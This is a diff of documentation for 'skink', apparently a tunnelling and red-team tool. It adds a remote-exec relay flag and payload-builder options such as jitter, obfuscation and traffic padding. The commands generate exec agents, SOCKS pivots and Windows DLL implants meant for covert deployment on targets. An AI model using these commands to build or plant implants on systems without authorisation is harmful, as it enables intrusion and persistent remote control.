@@ -71,6 +71,11 @@ SKINK_PASS=real-secret skink relay \
 ```
 Open firewall ports: `9009-9013`, `9090`, `9091`, `8080`. NO port forwarding needed (the VPS already has a public IP) — only firewall/security-group rules.
 
+Remote exec (`skink exec`) requires `--allow-exec` on the relay:
+```bash
+SKINK_PASS=secret skink relay --tunnel-port 9090 --allow-exec
+```
+
 ### Tunnels (expose local services / pivots / reverse shells)
 ```bash
 skink tunnel --server relay:9090 --type http    --local localhost:3000
@@ -103,13 +108,16 @@ skink payload exec  --relay relay:9090 --pass SECRET          # command exec age
 skink payload socks --relay relay:9090 --pass SECRET          # SOCKS5 pivot
 skink payload dll   --relay relay:9090 --pass SECRET          # Windows DLL
 # Options:
-#   --outfile PATH        output path (default: auto-named)
-#   --os/--arch           cross-compile (e.g. --os windows --arch amd64)
-#   --garble              obfuscate with garble
-#   --heartbeat N         heartbeat interval (default: 30s)
-#   --subdomain X         fixed subdomain (random if empty)
-#   --dummy-traffic 30s   traffic padding
-#   --transport wss|quic  alternative transports
+#   --outfile PATH           output path (default: auto-named)
+#   --os/--arch              cross-compile (e.g. --os windows --arch amd64)
+#   --garble                 obfuscate with garble
+#   --heartbeat N            heartbeat interval (default: 30s)
+#   --jitter 0.0-1.0         heartbeat jitter fraction (default: 0.4)
+#   --subdomain X            fixed subdomain (random if empty)
+#   --password X             Basic Auth password for HTTP tunnel
+#   --dummy-traffic 30s      traffic padding
+#   --transport wss|quic     alternative transports
+#   --socks5-port PORT       local SOCKS5 port (socks type only, default: 1080)
 ```
 Config is baked into the binary via ldflags — no config files or env vars at runtime. Output is a standalone binary deployable on any target with outbound connectivity.
 
